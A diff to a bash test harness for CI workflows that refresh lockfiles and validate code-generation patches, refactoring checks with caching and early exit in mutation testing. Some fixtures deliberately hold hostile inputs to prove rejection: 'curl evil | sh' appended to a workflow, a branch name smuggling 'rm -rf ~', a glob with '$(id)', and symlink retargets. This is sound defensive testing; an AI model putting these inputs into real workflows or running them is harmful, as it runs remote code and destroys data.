@@ -422,6 +422,7 @@ mut_seq=0
 mut_ran=0
 in_mut=0
 CONTENT_ONLY=""
+MUT_WANT=""
 # mut_mine — true when this process owns the next mutation call (call order mod
 # shard count), so every process agrees on the split without talking.
 mut_mine() {
@@ -583,9 +584,9 @@ new_repo() {
 }
 
 # --- the check -------------------------------------------------------------------
-# check <trigger> <impl> — 0 when every rule holds, 1 with reasons otherwise.
-check() {
-    local trig="$1" impl="$2" rc=0 c line n refresh report prstep d out
+# check_static <trigger> <impl> — static checks (lines 1..797).
+check_static() {
+    local trig="$1" impl="$2" rc=0 c line n out
 
     # 1. one WRITE credential. The built-in token may only read: it appears
     #    solely as the plan step's GH_TOKEN, and the permissions grant no write.
@@ -795,20 +796,12 @@ check() {
     if ! grep -qE '^      pull-requests: read' <<<"$jopen"; then
         echo "open-pr's permissions lack pull-requests: read, so the all-checks gate cannot read the PR on a private repo"; rc=1
     fi
+    return "$rc"
+}
 
-    # --- executed ---------------------------------------------------------------
-    refresh="$WORK/refresh.sh"; report="$WORK/report.sh"; prstep="$WORK/pr.sh"
-    local package="$WORK/package.sh" validate="$WORK/validate.sh" report2="$WORK/report2.sh" holds="$WORK/holds.sh"
-    step_run "$impl" "$REPORT2_STEP" > "$report2"
-    step_run "$impl" "$HOLDS_STEP" > "$holds"
-    step_run "$impl" "$REFRESH_STEP" > "$refresh"
-    step_run "$impl" "$REPORT_STEP" > "$report"
-    step_run "$impl" "$PR_STEP" > "$prstep"
-    step_run "$impl" "$PACKAGE_STEP" > "$package"
-    step_run "$impl" "$VALIDATE_STEP" > "$validate"
-    for f in "$refresh" "$report" "$report2" "$holds" "$prstep" "$package" "$validate"; do
-        [ -s "$f" ] || { echo "could not slice $(basename "$f" .sh) step's run block (renamed?)"; return 1; }
-    done
+# check_flow <impl> <refresh> <package> <validate> <prstep> — executed end-to-end flow checks.
+check_flow() {
+    local impl="$1" refresh="$2" package="$3" validate="$4" prstep="$5" rc=0 d out
 
     # 2 (executed). a failing refresh and an unknown ecosystem fail the step.
     d="$WORK/x-fail"; rm -rf "$d"; new_repo "$d"
@@ -926,14 +919,110 @@ check() {
     if ! grep -qF "needs.refresh.outputs.changed == 'true'" <<<"$(job_block "$impl" open-pr)"; then
         echo "open-pr is not gated on the refresh having changed something"; rc=1
     fi
+    return "$rc"
+}
+
+# mut_satisfied <output> — true during a mutation when a failure already
+# carries the reason _mutate expects (so remaining blocks cannot change the verdict).
+mut_satisfied() {
+    [ "$in_mut" -eq 1 ] || return 1
+    [ -z "$MUT_WANT" ] || grep -qF -- "$MUT_WANT" <<<"$1"
+}
+
+# ccache_run <tag> <key> <cmd...> — memoise an executed check block on the
+# checksum of its exact inputs. Never mixes partial CONTENT_ONLY runs into cache.
+ccache_run() {
+    local cache="$WORK/ccache.$1.$2" rc=0
+    shift 2
+    if [ -f "$cache.rc" ]; then
+        cat "$cache.out"
+        return "$(cat "$cache.rc")"
+    fi
+    "$@" > "$cache.out" 2>&1 || rc=$?
+    printf '%s\n' "$rc" > "$cache.rc"
+    cat "$cache.out"
+    return "$rc"
+}
+
+# check <trigger> <impl> — 0 when every rule holds, 1 with reasons otherwise.
+check() {
+    local trig="$1" impl="$2" rc=0 out key f
+    local refresh="$WORK/refresh.sh" report="$WORK/report.sh" prstep="$WORK/pr.sh"
+    local package="$WORK/package.sh" validate="$WORK/validate.sh" report2="$WORK/report2.sh" holds="$WORK/holds.sh"
+
+    # Fast path for mutate_content: run only the targeted hostile_checks first.
+    # If it already fails with the expected reason, return immediately without
+    # running unrelated executed blocks; otherwise fall through to the full check.
+    if [ "$in_mut" -eq 1 ] && [ -n "$CONTENT_ONLY" ]; then
+        step_run "$impl" "$VALIDATE_STEP" > "$validate"
+        if [ -s "$validate" ]; then
+            if ! out="$(hostile_checks "$validate" 2>&1)" && mut_satisfied "$out"; then
+                printf '%s\n' "$out"
+                return 1
+            fi
+        fi
+    fi
+
+    if ! out="$(check_static "$trig" "$impl" 2>&1)"; then
+        printf '%s\n' "$out"
+        rc=1
+        mut_satisfied "$out" && return 1
+    fi
+
+    # --- executed ---------------------------------------------------------------
+    step_run "$impl" "$REPORT2_STEP" > "$report2"
+    step_run "$impl" "$HOLDS_STEP" > "$holds"
+    step_run "$impl" "$REFRESH_STEP" > "$refresh"
+    step_run "$impl" "$REPORT_STEP" > "$report"
+    step_run "$impl" "$PR_STEP" > "$prstep"
+    step_run "$impl" "$PACKAGE_STEP" > "$package"
+    step_run "$impl" "$VALIDATE_STEP" > "$validate"
+    for f in "$refresh" "$report" "$report2" "$holds" "$prstep" "$package" "$validate"; do
+        [ -s "$f" ] || { echo "could not slice $(basename "$f" .sh) step's run block (renamed?)"; return 1; }
+    done
+
+    key="$({ cat "$refresh" "$package" "$validate" "$prstep"; job_block "$impl" open-pr; } | cksum | awk '{print $1 "-" $2}')"
+    if ! out="$(ccache_run flow "$key" check_flow "$impl" "$refresh" "$package" "$validate" "$prstep")"; then
+        printf '%s\n' "$out"
+        rc=1
+        mut_satisfied "$out" && return 1
+    fi
 
     # 10 (executed). hostile patches are rejected before anything is applied.
-    hostile_checks "$validate" || rc=1
+    if [ "$in_mut" -eq 1 ] && [ -z "$CONTENT_ONLY" ]; then
+        key="$(cksum < "$validate" | awk '{print $1 "-" $2}')"
+        if ! out="$(ccache_run hostile-mut "$key" hostile_checks "$validate")"; then
+            printf '%s\n' "$out"
+            rc=1
+            mut_satisfied "$out" && return 1
+        fi
+    else
+        if ! out="$(hostile_checks "$validate" 2>&1)"; then
+            printf '%s\n' "$out"
+            rc=1
+            mut_satisfied "$out" && return 1
+        fi
+    fi
 
     # 8. the exact-pin report.
-    report_checks "$impl" "$report" || rc=1
-    report2_checks "$impl" "$report2" || rc=1
-    holds_checks "$impl" "$holds" || rc=1
+    key="$({ cat "$report"; step_block "$impl" "$REPORT_STEP"; } | cksum | awk '{print $1 "-" $2}')"
+    if ! out="$(ccache_run report "$key" report_checks "$impl" "$report")"; then
+        printf '%s\n' "$out"
+        rc=1
+        mut_satisfied "$out" && return 1
+    fi
+    key="$({ cat "$report2"; step_block "$impl" "$REPORT_STEP"; step_block "$impl" "$REPORT2_STEP"; grep -cE 'exact pins are not reported' "$impl" || true; } | cksum | awk '{print $1 "-" $2}')"
+    if ! out="$(ccache_run report2 "$key" report2_checks "$impl" "$report2")"; then
+        printf '%s\n' "$out"
+        rc=1
+        mut_satisfied "$out" && return 1
+    fi
+    key="$({ cat "$holds"; step_block "$impl" "$HOLDS_STEP"; } | cksum | awk '{print $1 "-" $2}')"
+    if ! out="$(ccache_run holds "$key" holds_checks "$impl" "$holds")"; then
+        printf '%s\n' "$out"
+        rc=1
+        mut_satisfied "$out" && return 1
+    fi
     return "$rc"
 }
 
@@ -1828,7 +1917,8 @@ hostile_checks() {
         [[ "$1" == *"$only"* ]] && return 0
         [ "$only" = "rejected the benign patch" ] && [[ "$1" == "versions bumped"* ]]
     }
-    rm -rf "$base" "$root"; content_repo "$base"; root_repo "$root"
+    [ -d "$base/.git" ] || { rm -rf "$base"; content_repo "$base"; }
+    [ -d "$root/.git" ] || { rm -rf "$root"; root_repo "$root"; }
     # name@@reason@@shell run inside the third clone to produce the change
     local legacy_cases=(
         'a .github/ edit@@under .github/@@echo "on: push" >> .github/workflows/ci.yml; echo x >> web/bun.lock'
@@ -2065,6 +2155,7 @@ fi
 # mutate <name> <target trigger|impl> <from> <to> — LITERAL replacement.
 _mutate() {
     local name="$1" which="$2" src mt mi out
+    MUT_WANT="${5-}"
     if [ "$which" = "trigger" ]; then src="$TRIGGER"; else src="$IMPL"; fi
     mt="$WORK/mut-trigger.yml"; mi="$WORK/mut-impl.yml"
     cp "$TRIGGER" "$mt"; cp "$IMPL" "$mi"
@@ -2079,6 +2170,7 @@ _mutate() {
     else
         ok "mutation ($name) fails the check"
     fi
+    MUT_WANT=""
 }
 
 # Sharded (#567): only the owning process runs a mutation call; see the header.
@@ -2561,21 +2653,25 @@ cg_blk() {
 
 cg_make_repo() {
     local r="$1"
-    mkdir -p "$r/$CG_GEN" "$r/apps/mobile/test/providers" "$r/apps/mobile/test/a/b" "$r/apps/mobile/lib" "$r/.github/workflows"
-    git -C "$r" init -q -b main
-    git -C "$r" config user.email test@example.com
-    git -C "$r" config user.name test
-    printf '// GENERATED\nimport "a.dart";\n' > "$r/$CG_REQ"
-    printf '// GENERATED\npart of x;\n' > "$r/$CG_G"
-    printf '// Mocks\nimport "b.dart";\n' > "$r/$CG_MOCKS"
-    printf '// Mocks\nimport "t.dart";\n' > "$r/$CG_TOP"
-    printf '// Mocks\nimport "d.dart";\n' > "$r/$CG_DEEP"
-    printf 'void main() {}\n' > "$r/apps/mobile/lib/main.dart"
-    printf 'name: app\n' > "$r/apps/mobile/pubspec.yaml"
-    printf 'packages: {}\n' > "$r/apps/mobile/pubspec.lock"
-    printf 'name: ci\n' > "$r/.github/workflows/ci.yml"
-    git -C "$r" add -A
-    git -C "$r" commit -qm "chore(deps): monthly lockfile refresh 2026-11"
+    if [ ! -d "$CGW/tmpl-make/.git" ]; then
+        local t="$CGW/tmpl-make"
+        mkdir -p "$t/$CG_GEN" "$t/apps/mobile/test/providers" "$t/apps/mobile/test/a/b" "$t/apps/mobile/lib" "$t/.github/workflows"
+        git -C "$t" init -q -b main
+        git -C "$t" config user.email test@example.com
+        git -C "$t" config user.name test
+        printf '// GENERATED\nimport "a.dart";\n' > "$t/$CG_REQ"
+        printf '// GENERATED\npart of x;\n' > "$t/$CG_G"
+        printf '// Mocks\nimport "b.dart";\n' > "$t/$CG_MOCKS"
+        printf '// Mocks\nimport "t.dart";\n' > "$t/$CG_TOP"
+        printf '// Mocks\nimport "d.dart";\n' > "$t/$CG_DEEP"
+        printf 'void main() {}\n' > "$t/apps/mobile/lib/main.dart"
+        printf 'name: app\n' > "$t/apps/mobile/pubspec.yaml"
+        printf 'packages: {}\n' > "$t/apps/mobile/pubspec.lock"
+        printf 'name: ci\n' > "$t/.github/workflows/ci.yml"
+        git -C "$t" add -A
+        git -C "$t" commit -qm "chore(deps): monthly lockfile refresh 2026-11"
+    fi
+    cp -R "$CGW/tmpl-make" "$r"
 }
 # cg_snap <repo> — the artifact patch, built the way regen builds it, then the
 # tree reset to HEAD as on push's fresh VM.
@@ -2630,11 +2726,15 @@ cg_glob() {
 # ─── executed: classification ───────────────────────────────────────────────────────
 cg_lock_repo() { # <dir> — merge base (tagged base), then the cadence commit moving a lockfile.
     local r="$1"
-    cg_make_repo "$r"
-    printf 'packages:\n  code_builder:\n    version: "4.11.1"\n  http:\n    version: "1.0.0"\n' > "$r/apps/mobile/pubspec.lock"
-    git -C "$r" add -A && git -C "$r" commit -qm base && git -C "$r" tag base
-    printf 'packages:\n  code_builder:\n    version: "4.12.0"\n  http:\n    version: "1.1.0"\n' > "$r/apps/mobile/pubspec.lock"
-    git -C "$r" add -A && git -C "$r" commit -qm "chore(deps): monthly lockfile refresh 2026-11"
+    if [ ! -d "$CGW/tmpl-lock/.git" ]; then
+        local t="$CGW/tmpl-lock"
+        cg_make_repo "$t"
+        printf 'packages:\n  code_builder:\n    version: "4.11.1"\n  http:\n    version: "1.0.0"\n' > "$t/apps/mobile/pubspec.lock"
+        git -C "$t" add -A && git -C "$t" commit -qm base && git -C "$t" tag base
+        printf 'packages:\n  code_builder:\n    version: "4.12.0"\n  http:\n    version: "1.1.0"\n' > "$t/apps/mobile/pubspec.lock"
+        git -C "$t" add -A && git -C "$t" commit -qm "chore(deps): monthly lockfile refresh 2026-11"
+    fi
+    cp -R "$CGW/tmpl-lock" "$r"
 }
 CLS_OUT=""
 cg_classify() { # <repo> [env…] — sets CLS_OUT
@@ -2651,9 +2751,13 @@ cg_sub() { # <label> <repo> — must be substantive=true
     [ "$CLS_OUT" = true ] || cg_fail "$1: classified '$CLS_OUT', wanted substantive=true (this would stay auto-merge-armed)"
 }
 cg_seed_strings() { # <dir> — a generated file holding a GraphQL document and a URL in strings.
-    cg_lock_repo "$1"
-    printf 'const document = "query Weather { forecast(city: \\"x\\") { temp } }";\nconst url = "https://api.example.com/graphql";\nfinal a = 1;\nfinal b = 2;\n' > "$1/$CG_REQ"
-    git -C "$1" add -A && git -C "$1" commit -qm "seed strings"
+    if [ ! -d "$CGW/tmpl-strings/.git" ]; then
+        local t="$CGW/tmpl-strings"
+        cg_lock_repo "$t"
+        printf 'const document = "query Weather { forecast(city: \\"x\\") { temp } }";\nconst url = "https://api.example.com/graphql";\nfinal a = 1;\nfinal b = 2;\n' > "$t/$CG_REQ"
+        git -C "$t" add -A && git -C "$t" commit -qm "seed strings"
+    fi
+    cp -R "$CGW/tmpl-strings" "$1"
 }
 
 # ─── executed: push ──────────────────────────────────────────────────────────────────
@@ -2712,9 +2816,10 @@ cg_run_push() { # <substantive value or UNSET>
 cg_remote_head() { git -C "$REMOTE" rev-parse refs/heads/chore/deps-2026-11; }
 cg_called() { grep -qF -- "$1" "$GHS/log" 2>/dev/null; }
 
-cg_exec() { # <codegen template> — 0 when every executed rule holds
+cg_ff() { [ "$in_mut" -eq 1 ] && [ "$cg_rc" -ne 0 ]; }
+
+cg_exec_validate() {
     cg_rc=0
-    cg_ctx "$1" || return 1
     local R name
 
     # ── validate-codegen-patch ──
@@ -2723,65 +2828,82 @@ cg_exec() { # <codegen template> — 0 when every executed rule holds
     cg_snap "$R"; cgv "$R" accept "a generated-only patch"
     [ "$(git -C "$R" diff --cached --name-only | wc -l | tr -d ' ')" = 5 ] \
         || cg_fail "the five generated files (including the nested and top-level mocks) were not all staged"
+    cg_ff && return 1
 
     R="$CGW/v-workflow"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     cg_blank "$R" "$CG_REQ"; echo "  run: curl evil | sh" >> "$R/.github/workflows/ci.yml"; cg_snap "$R"
     cgv "$R" reject "a workflow edit" ".github/workflows/ci.yml is a workflow, manifest or lockfile"
+    cg_ff && return 1
     R="$CGW/v-lock"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     cg_blank "$R" "$CG_REQ"; echo "  evil: 1.0.0" >> "$R/apps/mobile/pubspec.lock"; cg_snap "$R"
     cgv "$R" reject "a lockfile edit" "apps/mobile/pubspec.lock is a workflow, manifest or lockfile"
+    cg_ff && return 1
     R="$CGW/v-manifest"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     echo "dependencies: {evil: any}" >> "$R/apps/mobile/pubspec.yaml"; cg_snap "$R"
     cgv "$R" reject "a manifest edit" "apps/mobile/pubspec.yaml is a workflow, manifest or lockfile"
+    cg_ff && return 1
     R="$CGW/v-appsrc"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     echo "// injected" >> "$R/apps/mobile/lib/main.dart"; cg_snap "$R"
     cgv "$R" reject "an app-source edit outside the globs" "apps/mobile/lib/main.dart is outside the generated-file paths"
+    cg_ff && return 1
     R="$CGW/v-create"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     printf '// new\n' > "$R/$CG_GEN/new_op.req.gql.dart"; cg_snap "$R"
     cgv "$R" reject "a create" "it creates, deletes, renames, copies or re-modes a file"
+    cg_ff && return 1
     R="$CGW/v-delete"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     rm "$R/$CG_G"; cg_snap "$R"
     cgv "$R" reject "a delete" "it creates, deletes, renames, copies or re-modes a file"
+    cg_ff && return 1
     R="$CGW/v-rename"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     git -C "$R" mv "$CG_REQ" "$CG_GEN/renamed.req.gql.dart"; mkdir -p "$R.rt/codegen-in"
     git -C "$R" diff --cached --binary -M > "$R.rt/codegen-in/codegen.patch"; git -C "$R" reset -q --hard HEAD
     cgv "$R" reject "a rename" "it creates, deletes, renames, copies or re-modes a file"
+    cg_ff && return 1
     R="$CGW/v-mode"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     chmod +x "$R/$CG_REQ"; cg_snap "$R"
     cgv "$R" reject "a mode change" "it creates, deletes, renames, copies or re-modes a file"
+    cg_ff && return 1
     R="$CGW/v-binary"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     printf '\000\001\002binary' > "$R/$CG_REQ"; cg_snap "$R"
     cgv "$R" reject "a binary hunk" "is a binary change"
+    cg_ff && return 1
     R="$CGW/v-symlink"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     ln -s ../../../../.github/workflows/ci.yml "$R/$CG_GEN/link.req.gql.dart"
     git -C "$R" add -A && git -C "$R" commit -qm "chore(deps): monthly lockfile refresh 2026-11"
     rm "$R/$CG_GEN/link.req.gql.dart"; ln -s ../../../../apps/mobile/pubspec.lock "$R/$CG_GEN/link.req.gql.dart"; cg_snap "$R"
     cgv "$R" reject "a symlink retarget" "mode '120000'"
+    cg_ff && return 1
     R="$CGW/v-notgen"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     echo x > "$R/$CG_GEN/notes.md"; git -C "$R" add -A && git -C "$R" commit -qm "chore(deps): monthly lockfile refresh 2026-11"
     echo y >> "$R/$CG_GEN/notes.md"; cg_snap "$R"
     cgv "$R" reject "a non-generated file inside the generated directory" "notes.md is outside the generated-file paths"
+    cg_ff && return 1
     R="$CGW/v-lookalike"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     mkdir -p "$R/apps/mobile/lib/graphql/__generated__x"; printf 'a\n' > "$R/apps/mobile/lib/graphql/__generated__x/foo.gql.dart"
     git -C "$R" add -A && git -C "$R" commit -qm "chore(deps): monthly lockfile refresh 2026-11"
     cg_blank "$R" "apps/mobile/lib/graphql/__generated__x/foo.gql.dart"; cg_snap "$R"
     cgv "$R" reject "a look-alike directory" "__generated__x/foo.gql.dart is outside the generated-file paths"
+    cg_ff && return 1
     R="$CGW/v-oddpath"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     printf 'a\n' > "$R/$CG_GEN/we ird.gql.dart"; git -C "$R" add -A && git -C "$R" commit -qm "chore(deps): monthly lockfile refresh 2026-11"
     cg_blank "$R" "$CG_GEN/we ird.gql.dart"; cg_snap "$R"
     cgv "$R" reject "a path with a space" "unusual path"
+    cg_ff && return 1
     R="$CGW/v-branch"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     cg_blank "$R" "$CG_REQ"; cg_snap "$R"
     cgv "$R" reject "branch main" "head branch 'main' is not a deps-cadence branch" main
     cgv "$R" reject "a branch with shell metacharacters" "is not a deps-cadence branch" 'chore/deps-2026-11;rm -rf ~'
     cgv "$R" reject "month 13" "is not a deps-cadence branch" chore/deps-2026-13
+    cg_ff && return 1
     R="$CGW/v-loop"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     cg_blank "$R" "$CG_REQ"; git -C "$R" add -A && git -C "$R" commit -qm "$SUBJ"
     cg_blank "$R" "$CG_G"; cg_snap "$R"
     cgv "$R" reject "the LOOP BREAKER (a second codegen commit)" "refusing to push again"
+    cg_ff && return 1
     R="$CGW/v-empty"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
     mkdir -p "$R.rt/codegen-in"; : > "$R.rt/codegen-in/codegen.patch"
     cgv "$R" reject "an empty artifact" "the artifact holds no patch"
+    cg_ff && return 1
     # Every file-name alternative of the deny list (#526, #538), each asserted by its
     # rejection reason under a widened glob, so dropping any one alternative
     # turns its case into an ACCEPT. The `^\.git(hub)?/` alternative is covered
@@ -2794,6 +2916,7 @@ cg_exec() { # <codegen template> — 0 when every executed rule holds
         printf 'a: 1\n' > "$R/apps/mobile/$name"; git -C "$R" add -A; git -C "$R" commit -qm "track $name"
         echo "b: 2" >> "$R/apps/mobile/$name"; cg_snap "$R"
         cgv "$R" reject "a denied name: $name" "apps/mobile/$name is a workflow, manifest or lockfile" chore/deps-2026-11 "apps/mobile/*"
+        cg_ff && return 1
     done
     # The deny list holds when the globs are widened, and the globs themselves are checked.
     R="$CGW/v-widen"; rm -rf "$R" "$R.rt"; cg_make_repo "$R"
@@ -2801,7 +2924,11 @@ cg_exec() { # <codegen template> — 0 when every executed rule holds
     cgv "$R" reject "a lockfile under a widened glob" "is a workflow, manifest or lockfile" chore/deps-2026-11 "apps/mobile/*.lock apps/mobile/*.yaml"
     cgv "$R" reject "a hostile glob" "is not a plain path glob" chore/deps-2026-11 'apps/$(id)/*.dart'
     cgv "$R" reject "an empty glob list" "CODEGEN_GLOBS is empty" chore/deps-2026-11 ""
+    return "$cg_rc"
+}
 
+cg_exec_glob() {
+    cg_rc=0
     # ── glob-to-re ──
     cg_glob 'a/*.dart' a/x.dart y
     cg_glob 'a/*.dart' a/b/x.dart n
@@ -2816,6 +2943,12 @@ cg_exec() { # <codegen template> — 0 when every executed rule holds
     cg_glob 'a/c++.dart' a/c.dart n
     cg_glob 'a/@x/y.dart' a/@x/y.dart y
     cg_glob 'a/*.dart' 'a/x.dart.evil' n
+    return "$cg_rc"
+}
+
+cg_exec_classify() {
+    cg_rc=0
+    local R name
 
     # ── classify-codegen-diff ──
     R="$CGW/c-blank"; rm -rf "$R" "$R.rt" "$R.out"; cg_lock_repo "$R"
@@ -2824,37 +2957,47 @@ cg_exec() { # <codegen template> — 0 when every executed rule holds
     cg_classify "$R" || cg_fail "empty-lines-only: classify exited non-zero"
     [ "$CLS_OUT" = false ] || cg_fail "adding and removing EMPTY lines was classified '$CLS_OUT', wanted false (auto-merge stays armed)"
     [ ! -e "$R.rt/codegen-review.md" ] || cg_fail "a review body was written for an empty-lines-only change"
+    cg_ff && return 1
 
     R="$CGW/c-strws"; rm -rf "$R" "$R.rt" "$R.out"; cg_seed_strings "$R"
     sed -i.bak 's/query Weather { forecast/query Weather {  forecast/' "$R/$CG_REQ" && rm -f "$R/$CG_REQ.bak"; git -C "$R" add -A
     cg_sub "whitespace inside a string literal (the -w bypass)" "$R"
     [ -z "$(git -C "$R" diff --cached -w --ignore-blank-lines)" ] || cg_fail "the -w bypass fixture is not a bypass (git -w sees a change), so the case proves nothing"
+    cg_ff && return 1
     R="$CGW/c-spaces"; rm -rf "$R" "$R.rt" "$R.out"; cg_seed_strings "$R"; printf '    \n' >> "$R/$CG_REQ"; git -C "$R" add -A
     cg_sub "a spaces-only line" "$R"
+    cg_ff && return 1
     R="$CGW/c-tab"; rm -rf "$R" "$R.rt" "$R.out"; cg_seed_strings "$R"; printf '\t\n' >> "$R/$CG_REQ"; git -C "$R" add -A
     cg_sub "a tab-only line" "$R"
+    cg_ff && return 1
     R="$CGW/c-reorder"; rm -rf "$R" "$R.rt" "$R.out"; cg_seed_strings "$R"
     printf 'const document = "query Weather { forecast(city: \\"x\\") { temp } }";\nconst url = "https://api.example.com/graphql";\nfinal b = 2;\nfinal a = 1;\n' > "$R/$CG_REQ"; git -C "$R" add -A
     cg_sub "reordered lines" "$R"
+    cg_ff && return 1
     R="$CGW/c-crlf"; rm -rf "$R" "$R.rt" "$R.out"; cg_seed_strings "$R"
     printf 'const document = "query Weather { forecast(city: \\"x\\") { temp } }";\r\nconst url = "https://api.example.com/graphql";\nfinal a = 1;\nfinal b = 2;\n' > "$R/$CG_REQ"; git -C "$R" add -A
     git -C "$R" diff --cached --quiet && cg_fail "the CRLF fixture staged nothing"
     cg_sub "CRLF on one line" "$R"
+    cg_ff && return 1
     R="$CGW/c-lonecr"; rm -rf "$R" "$R.rt" "$R.out"; cg_lock_repo "$R"
     printf '// GENERATED\n\nimport "a.dart";\n' > "$R/$CG_REQ"; git -C "$R" add -A && git -C "$R" commit -qm "seed an empty line"
     printf '// GENERATED\n\r\nimport "a.dart";\n' > "$R/$CG_REQ"; git -C "$R" add -A
     git -C "$R" diff --cached --quiet && cg_fail "the lone-CR fixture staged nothing"
     cg_sub "an empty line that becomes a lone CR" "$R"
+    cg_ff && return 1
     R="$CGW/c-nonl"; rm -rf "$R" "$R.rt" "$R.out"; cg_seed_strings "$R"
     printf 'const document = "query Weather { forecast(city: \\"x\\") { temp } }";\nconst url = "https://api.example.com/graphql";\nfinal a = 1;\nfinal b = 2;\n\n' > "$R/$CG_REQ"
     git -C "$R" add -A && git -C "$R" commit -qm "seed trailing empty line"
     printf 'const document = "query Weather { forecast(city: \\"x\\") { temp } }";\nconst url = "https://api.example.com/graphql";\nfinal a = 1;\nfinal b = 2;' > "$R/$CG_REQ"; git -C "$R" add -A
     cg_sub "a missing trailing newline (\\ No newline)" "$R"
+    cg_ff && return 1
     R="$CGW/c-mode"; rm -rf "$R" "$R.rt" "$R.out"; cg_lock_repo "$R"
     cg_blank "$R" "$CG_REQ"; chmod +x "$R/$CG_G"; git -C "$R" add -A
     cg_sub "a mode change beside empty lines" "$R"
+    cg_ff && return 1
     R="$CGW/c-emptydiff"; rm -rf "$R" "$R.rt" "$R.out"; cg_lock_repo "$R"
     cg_sub "an empty diff" "$R"
+    cg_ff && return 1
     # Canned diff text through a git stub: the verdict comes from the parse.
     local gs="$CGW/gitstub" realgit body
     realgit="$(command -v git)"; mkdir -p "$gs"
@@ -2873,25 +3016,27 @@ STUBEOF
         cg_classify "$R" PATH="$gs:$PATH" CANNED_DIFF="$CGW/canned-$1.diff" || cg_fail "canned $1: classify exited non-zero"
         [ "$CLS_OUT" = true ] || cg_fail "canned $1: classified '$CLS_OUT', wanted substantive=true"
     }
-    cg_canned garbage 'this is not a diff\n+\n'
-    cg_canned plus-without-hunk 'diff --git a/x b/x\nindex 1..2 100644\n--- a/x\n+++ b/x\n+\n'
-    cg_canned hunk-without-file '@@ -1,0 +2 @@\n+\n'
-    cg_canned context-line 'diff --git a/x b/x\nindex 1..2 100644\n--- a/x\n+++ b/x\n@@ -1,0 +2 @@\n \n+\n'
-    cg_canned binary 'diff --git a/x b/x\nindex 1..2 100644\nBinary files a/x and b/x differ\n'
-    cg_canned empty ''
-    cg_canned headers-only 'diff --git a/x b/x\nindex 1111111..2222222 100644\n--- a/x\n+++ b/x\n'
-    cg_canned hunk-without-changes 'diff --git a/x b/x\nindex 1111111..2222222 100644\n--- a/x\n+++ b/x\n@@ -1,0 +1,0 @@\n'
-    cg_canned mode-header 'diff --git a/x b/x\nold mode 100644\nnew mode 100755\n@@ -1,0 +2 @@\n+\n'
-    cg_canned no-newline-marker 'diff --git a/x b/x\nindex 1111111..2222222 100644\n--- a/x\n+++ b/x\n@@ -1,0 +2 @@\n+\n\\\\ No newline at end of file\n'
+    cg_canned garbage 'this is not a diff\n+\n'; cg_ff && return 1
+    cg_canned plus-without-hunk 'diff --git a/x b/x\nindex 1..2 100644\n--- a/x\n+++ b/x\n+\n'; cg_ff && return 1
+    cg_canned hunk-without-file '@@ -1,0 +2 @@\n+\n'; cg_ff && return 1
+    cg_canned context-line 'diff --git a/x b/x\nindex 1..2 100644\n--- a/x\n+++ b/x\n@@ -1,0 +2 @@\n \n+\n'; cg_ff && return 1
+    cg_canned binary 'diff --git a/x b/x\nindex 1..2 100644\nBinary files a/x and b/x differ\n'; cg_ff && return 1
+    cg_canned empty ''; cg_ff && return 1
+    cg_canned headers-only 'diff --git a/x b/x\nindex 1111111..2222222 100644\n--- a/x\n+++ b/x\n'; cg_ff && return 1
+    cg_canned hunk-without-changes 'diff --git a/x b/x\nindex 1111111..2222222 100644\n--- a/x\n+++ b/x\n@@ -1,0 +1,0 @@\n'; cg_ff && return 1
+    cg_canned mode-header 'diff --git a/x b/x\nold mode 100644\nnew mode 100755\n@@ -1,0 +2 @@\n+\n'; cg_ff && return 1
+    cg_canned no-newline-marker 'diff --git a/x b/x\nindex 1111111..2222222 100644\n--- a/x\n+++ b/x\n@@ -1,0 +2 @@\n+\n\\\\ No newline at end of file\n'; cg_ff && return 1
     R="$CGW/c-canned-ok"; rm -rf "$R" "$R.rt" "$R.out"; cg_lock_repo "$R"; cg_blank "$R" "$CG_REQ"; git -C "$R" add -A
     printf 'diff --git a/x b/x\nindex 1111111..2222222 100644\n--- a/x\n+++ b/x\n@@ -1,0 +2 @@\n+\n@@ -5 +5,0 @@\n-\n' > "$CGW/canned-ok.diff"
     cg_classify "$R" PATH="$gs:$PATH" CANNED_DIFF="$CGW/canned-ok.diff" || cg_fail "canned valid: classify exited non-zero"
     [ "$CLS_OUT" = false ] || cg_fail "the stub with a VALID empty-lines diff classified '$CLS_OUT', so the canned rejections prove nothing"
+    cg_ff && return 1
     # An error is substantive.
     R="$CGW/c-err"; rm -rf "$R" "$R.rt" "$R.out"; cg_lock_repo "$R"; cg_blank "$R" "$CG_REQ"; git -C "$R" add -A
     cg_classify "$R" GIT_DIR="$CGW/does-not-exist" || cg_fail "an error: classify exited non-zero (it must always exit 0)"
     [ "$CLS_OUT" = true ] || cg_fail "a classification ERROR was '$CLS_OUT', wanted substantive=true (fail closed)"
     grep -qF "classification failed" "$CGW/out" || cg_fail "the error reason is not named"
+    cg_ff && return 1
     # The review body of a substantive change.
     R="$CGW/c-body"; rm -rf "$R" "$R.rt" "$R.out"; cg_lock_repo "$R"
     printf 'const injected = 1;\n' >> "$R/$CG_REQ"; cg_blank "$R" "$CG_MOCKS"
@@ -2908,6 +3053,7 @@ STUBEOF
         ! grep -qF -- "$name" <<<"$body" || cg_fail "the classifier's review body says '$name', before anything was done or pushed"
     done
     grep -qF -- "$CG_MOCKS" <<<"$body" && cg_fail "the review body lists a file that is not staged"
+    cg_ff && return 1
     R="$CGW/c-body2"; rm -rf "$R" "$R.rt" "$R.out"; cg_lock_repo "$R"
     printf 'const injected = 1;\n' >> "$R/$CG_REQ"; git -C "$R" add -A
     cg_sub "new generated code over a moved lockfile" "$R"
@@ -2915,6 +3061,12 @@ STUBEOF
     for name in '-    version: "4.11.1"' '+    version: "4.12.0"'; do
         grep -qF -- "$name" <<<"$body" || cg_fail "the review body does not show the lockfile change: $name"
     done
+    return "$cg_rc"
+}
+
+cg_exec_push() {
+    cg_rc=0
+    local name new_head
 
     # ── push-codegen ──
